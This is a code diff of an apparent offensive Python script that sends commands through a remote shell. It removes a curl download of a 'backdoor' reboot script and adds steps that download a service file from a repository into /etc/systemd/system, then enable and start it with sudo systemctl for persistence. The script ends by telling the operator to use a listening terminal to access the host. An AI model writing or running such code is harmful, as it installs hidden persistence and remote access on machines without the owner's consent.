@@ -45,16 +45,6 @@ try:
         output += shell.recv(4096).decode("utf-8")     
     print(output)
     
-    # get backdoor
-    reboot_link = f"{repo_path}/main/start_on_reboot.py\n"
-    shell.send((f"curl -o boot.py {reboot_link}").encode())
-    print("Downloading reboot script...")
-    time.sleep(1)
-    output = ""
-    while shell.recv_ready():
-        output += shell.recv(4096).decode("utf-8")     
-    print(output)
-    
     # get config
     config_link = f"{repo_path}/main/config.py\n"
     shell.send((f"curl -O {config_link}").encode())
@@ -65,7 +55,55 @@ try:
         output += shell.recv(4096).decode("utf-8")     
     print(output)
     
-    shell.send(b"python zggrep.py\n")
+    # TODO uncomment when testing without start at bottom
+    # shell.send(b"python zggrep.py\n")
+    # time.sleep(1)
+    
+    shell.send(b"cd ../../etc/systemd/system\n")
+    # TODO delete after testing
+    output = ""
+    while shell.recv_ready():
+        output += shell.recv(4096).decode("utf-8")     
+    print(output)
+    
+    service_link = f"{repo_path}/main/persist.service\n"
+    shell.send((f"curl -o zggrep.service {service_link}").encode())
+    print("Downloading service job file...")
+    time.sleep(1)
+    output = ""
+    while shell.recv_ready():
+        output += shell.recv(4096).decode("utf-8")     
+    print(output)
+    
+    shell.send(b"sudo systemctl daemon-reload\n")
+    # TODO delete after testing
+    output = ""
+    while shell.recv_ready():
+        output += shell.recv(4096).decode("utf-8")     
+    print(output)
+    
+    shell.send(b"sudo systemctl enable zggrep.service\n")
+    # TODO delete after testing
+    output = ""
+    while shell.recv_ready():
+        output += shell.recv(4096).decode("utf-8")     
+    print(output)
+    
+    # TODO test without following lines
+    shell.send(b"sudo systemctl start zggrep.service\n")
+    # TODO delete after testing
+    output = ""
+    while shell.recv_ready():
+        output += shell.recv(4096).decode("utf-8")     
+    print(output)
+    
+    # TODO test without following lines
+    shell.send(b"journalctl -u zggrep --no-pager\n")
+    # TODO delete after testing
+    output = ""
+    while shell.recv_ready():
+        output += shell.recv(4096).decode("utf-8")     
+    print(output)
     
     print("Payload has run, use the listening terminal to access host.")
     while True:
